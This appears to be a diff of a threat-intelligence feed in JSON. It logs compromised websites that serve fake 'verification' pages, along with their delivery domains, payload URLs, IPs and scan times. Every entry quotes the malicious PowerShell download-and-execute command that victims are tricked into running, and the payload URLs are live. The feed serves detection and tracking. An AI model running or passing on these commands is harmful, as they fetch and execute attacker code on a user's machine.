@@ -1,5 +1,63 @@
 [
   {
+    "UrlDomain": "brandsnewsmw.com",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/f75eca5493d7a200"
+    ],
+    "IP": [
+      "41.75.114.41"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/f75eca5493d7a200')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/f75eca5493d7a200"
+    ],
+    "ReportId": "cmx12eiq5054v0omlxc7womop",
+    "ScannedAt": "2026-11-28T23:52:09.852000+00:00"
+  },
+  {
+    "UrlDomain": "www.coonfiance.com.br",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/4632f466f573fdba"
+    ],
+    "IP": [
+      "108.167.188.178"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/4632f466f573fdba')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/4632f466f573fdba"
+    ],
+    "ReportId": "cmx12cuky053b0omluxgkznzj",
+    "ScannedAt": "2026-11-28T23:50:51.922000+00:00"
+  },
+  {
+    "UrlDomain": "olbiacommunityhub.it",
+    "DeliveryUrl": [
+      "cfverification.com"
+    ],
+    "PayloadUrl": [
+      "https://cfverification.com/8pchkbdes5/a9e0b4d731d02e3f",
+      "https://olbiacommunityhub.it/"
+    ],
+    "IP": [
+      "46.28.0.52"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/a9e0b4d731d02e3f')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cfverification.com/8pchkbdes5/a9e0b4d731d02e3f"
+    ],
+    "ReportId": "cmx11k8hk04yc0omlybs7rvx7",
+    "ScannedAt": "2026-11-28T23:28:36.865000+00:00"
+  },
+  {
     "UrlDomain": "cubangovidros.com.br",
     "DeliveryUrl": [
       "cfverification.com"
@@ -2349,22 +2407,5 @@
     ],
     "ReportId": "cmwwv1wul081m0omlm3tfl1hc",
     "ScannedAt": "2026-11-26T01:15:19.635000+00:00"
-  },
-  {
-    "UrlDomain": "www.slusaria.pl",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/27df94cce9da1af5"
-    ],
-    "IP": [
-      "116.202.130.125"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmwwrflwh07q50omlekf5zm7a",
-    "ScannedAt": "2026-11-25T23:34:00.107000+00:00"
   }
 ]
